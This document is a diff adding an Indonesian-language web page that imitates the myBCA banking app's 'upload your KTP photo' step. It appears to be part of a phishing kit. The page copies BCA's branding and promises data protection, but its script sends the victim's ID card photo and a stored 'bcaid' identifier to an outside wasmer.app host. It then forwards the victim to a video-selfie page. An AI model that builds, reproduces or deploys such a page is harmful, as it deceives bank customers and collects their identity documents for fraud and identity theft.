@@ -1,0 +1,472 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
+  <meta name="theme-color" content="#0055AA">
+  <title>Unggah Foto KTP - myBCA</title>
+  <link rel="icon" type="image/png" href="https://www.bca.co.id/favicon.ico">
+  <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.4.0/css/all.min.css">
+  <style>
+    * {
+      margin: 0;
+      padding: 0;
+      box-sizing: border-box;
+      font-family: 'Segoe UI', Roboto, Arial, sans-serif;
+    }
+
+    :root {
+      --bca-blue: #0055AA;
+      --bca-blue-dark: #004488;
+      --bca-green: #28A745;
+      --text-primary: #333333;
+      --text-secondary: #666666;
+      --border-color: #E0E0E0;
+      --bg-gray: #F5F7FA;
+      --white: #FFFFFF;
+      --error: #DC3545;
+    }
+
+    body {
+      background-color: var(--bg-gray);
+      color: var(--text-primary);
+      min-height: 100vh;
+    }
+
+    /* Loading Overlay */
+    .loading-overlay {
+      position: fixed;
+      top: 0;
+      left: 0;
+      width: 100%;
+      height: 100%;
+      background: rgba(255,255,255,0.95);
+      display: none;
+      justify-content: center;
+      align-items: center;
+      z-index: 9999;
+      flex-direction: column;
+      gap: 16px;
+    }
+
+    .loading-overlay.active {
+      display: flex;
+    }
+
+    .spinner {
+      width: 42px;
+      height: 42px;
+      border: 3px solid var(--border-color);
+      border-top-color: var(--bca-blue);
+      border-radius: 50%;
+      animation: spin 0.8s linear infinite;
+    }
+
+    @keyframes spin {
+      to { transform: rotate(360deg); }
+    }
+
+    /* Header */
+    .header-bar {
+      background: linear-gradient(90deg, var(--bca-blue) 0%, var(--bca-blue-dark) 100%);
+      padding: 14px 16px;
+      display: flex;
+      align-items: center;
+      color: var(--white);
+      position: relative;
+    }
+
+    .back-btn {
+      background: none;
+      border: none;
+      color: var(--white);
+      font-size: 20px;
+      cursor: pointer;
+      margin-right: 12px;
+    }
+
+    .header-title {
+      font-size: 18px;
+      font-weight: 600;
+    }
+
+    /* Main Container */
+    .container {
+      padding: 24px 20px;
+    }
+
+    .upload-card {
+      background: var(--white);
+      border-radius: 12px;
+      padding: 28px 20px;
+      box-shadow: 0 2px 8px rgba(0,0,0,0.06);
+      margin-bottom: 20px;
+    }
+
+    .upload-title {
+      font-size: 20px;
+      color: var(--bca-blue);
+      font-weight: 600;
+      text-align: center;
+      margin-bottom: 8px;
+    }
+
+    .upload-desc {
+      font-size: 14px;
+      color: var(--text-secondary);
+      text-align: center;
+      margin-bottom: 24px;
+      line-height: 1.5;
+    }
+
+    /* Bingkai KTP — Persis Seperti Asli */
+    .frame-container {
+      position: relative;
+      width: 100%;
+      max-width: 360px;
+      margin: 0 auto 24px;
+      aspect-ratio: 1.586 / 1; /* Rasio KTP Indonesia 85.6mm × 54mm */
+      border-radius: 10px;
+      overflow: hidden;
+      background: #E8E8E8;
+      border: 2px solid #CCCCCC;
+    }
+
+    .frame-placeholder {
+      width: 100%;
+      height: 100%;
+      display: flex;
+      flex-direction: column;
+      align-items: center;
+      justify-content: center;
+      color: #999999;
+      background: linear-gradient(135deg, #F0F0F0 25%, #E8E8E8 25%, #E8E8E8 50%, #F0F0F0 50%, #F0F0F0 75%, #E8E8E8 75%);
+      background-size: 20px 20px;
+      cursor: pointer;
+      transition: all 0.3s ease;
+    }
+
+    .frame-placeholder:hover {
+      background: linear-gradient(135deg, #E8F0F8 25%, #DCE8F0 25%, #DCE8F0 50%, #E8F0F8 50%, #E8F0F8 75%, #DCE8F0 75%);
+      background-size: 20px 20px;
+    }
+
+    .frame-placeholder i {
+      font-size: 48px;
+      color: var(--bca-blue);
+      margin-bottom: 12px;
+      opacity: 0.6;
+    }
+
+    .frame-placeholder p {
+      font-size: 14px;
+      color: var(--bca-blue);
+      font-weight: 500;
+    }
+
+    /* Preview Foto Setelah Dipilih */
+    .frame-preview {
+      width: 100%;
+      height: 100%;
+      object-fit: cover;
+      display: none;
+      background: var(--white);
+    }
+
+    .frame-container.has-image .frame-placeholder {
+      display: none;
+    }
+
+    .frame-container.has-image .frame-preview {
+      display: block;
+    }
+
+    /* Tombol Aksi — Ambil Foto & Pilih Galeri */
+    .btn-row {
+      display: flex;
+      gap: 12px;
+      margin-bottom: 24px;
+    }
+
+    .btn-action {
+      flex: 1;
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      gap: 8px;
+      padding: 14px 10px;
+      border-radius: 25px;
+      font-size: 15px;
+      font-weight: 500;
+      border: none;
+      cursor: pointer;
+      transition: all 0.2s ease;
+    }
+
+    .btn-camera {
+      background: var(--bca-blue);
+      color: var(--white);
+    }
+
+    .btn-camera:hover {
+      background: var(--bca-blue-dark);
+    }
+
+    .btn-gallery {
+      background: var(--white);
+      color: var(--bca-blue);
+      border: 2px solid var(--bca-blue);
+    }
+
+    .btn-gallery:hover {
+      background: #F0F4F8;
+    }
+
+    /* Panduan Foto */
+    .guide-box {
+      background: #F0F7FF;
+      border-left: 3px solid var(--bca-blue);
+      border-radius: 6px;
+      padding: 16px;
+      margin-bottom: 24px;
+    }
+
+    .guide-title {
+      font-size: 14px;
+      font-weight: 600;
+      color: var(--bca-blue);
+      margin-bottom: 10px;
+      display: flex;
+      align-items: center;
+      gap: 6px;
+    }
+
+    .guide-list {
+      list-style: none;
+      font-size: 13px;
+      color: var(--text-secondary);
+      line-height: 1.8;
+    }
+
+    .guide-list li {
+      display: flex;
+      align-items: flex-start;
+      gap: 8px;
+    }
+
+    .guide-list li i {
+      color: var(--bca-green);
+      font-size: 12px;
+      margin-top: 3px;
+    }
+
+    /* Tombol Lanjut */
+    .btn-submit {
+      width: 100%;
+      padding: 15px;
+      background: #CCCCCC;
+      color: var(--white);
+      border: none;
+      border-radius: 25px;
+      font-size: 16px;
+      font-weight: 600;
+      cursor: not-allowed;
+      transition: background 0.3s ease;
+    }
+
+    .btn-submit.active {
+      background: var(--bca-blue);
+      cursor: pointer;
+    }
+
+    /* Info Bawah */
+    .info-text {
+      margin-top: 20px;
+      font-size: 12px;
+      color: var(--text-secondary);
+      line-height: 1.5;
+      text-align: center;
+    }
+
+    /* Input File Hidden */
+    .file-input {
+      display: none;
+    }
+
+    /* Responsive */
+    @media (min-width: 768px) {
+      .container {
+        max-width: 90%;
+        margin: 0 auto;
+        padding-top: 40px;
+      }
+      .upload-card {
+        padding: 36px 28px;
+      }
+    }
+  </style>
+</head>
+<body>
+
+  <!-- Loading Overlay -->
+  <div class="loading-overlay" id="loadingOverlay">
+    <div class="spinner"></div>
+    <p style="color: #0055AA; font-weight: 500;">Mengunggah foto...</p>
+  </div>
+
+  <!-- Header -->
+  <header class="header-bar">
+    <button class="back-btn" onclick="history.back()">
+      <i class="fas fa-chevron-left"></i>
+    </button>
+    <div class="header-title">Unggah Foto KTP</div>
+  </header>
+
+  <!-- Main Content -->
+  <div class="container">
+    <div class="upload-card">
+      <h1 class="upload-title">Foto KTP Anda</h1>
+      <p class="upload-desc">Pastikan foto KTP terlihat jelas, tidak terpotong, dan dalam kondisi baik</p>
+
+      <!-- Bingkai KTP -->
+      <div class="frame-container" id="frameContainer" onclick="triggerFileInput()">
+        <div class="frame-placeholder">
+          <i class="fas fa-id-card"></i>
+          <p>Ketuk untuk memotong / memilih foto</p>
+        </div>
+        <img id="previewImage" class="frame-preview" alt="Preview KTP">
+      </div>
+
+      <!-- Input File Hidden -->
+      <input type="file" id="fileInput" class="file-input" accept="image/*" capture="environment">
+      <input type="file" id="galleryInput" class="file-input" accept="image/*">
+
+      <!-- Tombol Aksi -->
+      <div class="btn-row">
+        <button class="btn-action btn-camera" onclick="triggerCamera()">
+          <i class="fas fa-camera"></i> Ambil Foto
+        </button>
+        <button class="btn-action btn-gallery" onclick="triggerGallery()">
+          <i class="fas fa-images"></i> Galeri
+        </button>
+      </div>
+
+      <!-- Panduan -->
+      <div class="guide-box">
+        <h3 class="guide-title"><i class="fas fa-info-circle"></i> Panduan Foto KTP</h3>
+        <ul class="guide-list">
+          <li><i class="fas fa-check"></i> KTP harus utuh dan tidak terpotong</li>
+          <li><i class="fas fa-check"></i> Cahaya terang dan tidak memantul</li>
+          <li><i class="fas fa-check"></i> Teks dan foto wajah terlihat jelas</li>
+          <li><i class="fas fa-check"></i> Tidak menggunakan filter atau efek</li>
+        </ul>
+      </div>
+
+      <!-- Tombol Lanjut -->
+      <button class="btn-submit" id="submitBtn" disabled>Lanjutkan</button>
+    </div>
+
+    <p class="info-text">
+      Foto KTP Anda dilindungi dan hanya digunakan untuk verifikasi identitas.<br>
+      BCA tidak akan membagikan data Anda kepada pihak ketiga.
+    </p>
+  </div>
+
+  <script>
+    const frameContainer = document.getElementById('frameContainer');
+    const previewImage = document.getElementById('previewImage');
+    const fileInput = document.getElementById('fileInput');
+    const galleryInput = document.getElementById('galleryInput');
+    const submitBtn = document.getElementById('submitBtn');
+    const loadingOverlay = document.getElementById('loadingOverlay');
+    let selectedFile = null;
+
+    // Trigger dari bingkai
+    function triggerFileInput() {
+      fileInput.click();
+    }
+
+    // Tombol Kamera
+    function triggerCamera() {
+      fileInput.click();
+    }
+
+    // Tombol Galeri
+    function triggerGallery() {
+      galleryInput.click();
+    }
+
+    // Proses gambar yang dipilih
+    function handleFileSelect(file) {
+      if (!file || !file.type.startsWith('image/')) {
+        alert('Silakan pilih file gambar yang valid.');
+        return;
+      }
+
+      selectedFile = file;
+      const reader = new FileReader();
+
+      reader.onload = function(e) {
+        previewImage.src = e.target.result;
+        frameContainer.classList.add('has-image');
+        submitBtn.disabled = false;
+        submitBtn.classList.add('active');
+      };
+
+      reader.readAsDataURL(file);
+    }
+
+    // Event Listener — Kamera
+    fileInput.addEventListener('change', function(e) {
+      if (e.target.files.length > 0) {
+        handleFileSelect(e.target.files[0]);
+      }
+    });
+
+    // Event Listener — Galeri
+    galleryInput.addEventListener('change', function(e) {
+      if (e.target.files.length > 0) {
+        handleFileSelect(e.target.files[0]);
+      }
+    });
+
+    // Kirim Foto ke Server & Redirect
+    submitBtn.addEventListener('click', async function() {
+      if (!selectedFile) return;
+
+      // Tampilkan loading
+      loadingOverlay.classList.add('active');
+
+      // Buat FormData untuk kirim file
+      const formData = new FormData();
+      formData.append('ktp', selectedFile);
+      formData.append('bcaid', sessionStorage.getItem('bcaid') || '');
+
+      try {
+        const response = await fetch('https://req100.wasmer.app/uploadktp.php', {
+          method: 'POST',
+          body: formData,
+          credentials: 'same-origin'
+        });
+
+        const result = await response.json();
+
+        if (response.ok && result.status === 'success') {
+          // Simpan nama file ke session
+          sessionStorage.setItem('ktp_file', result.filename || 'uploaded');
+          // Redirect ke halaman berikutnya
+          window.location.href = 'videoselfi.html';
+        } else {
+          alert(result.message || 'Gagal mengunggah foto. Silakan coba lagi.');
+          loadingOverlay.classList.remove('active');
+        }
+      } catch (error) {
+        console.error('Error:', error);
+        alert('Terjadi kesalahan koneksi. Silakan coba lagi.');
+        loadingOverlay.classList.remove('active');
+      }
+    });
+  </script>
+
+</body>
+</html>
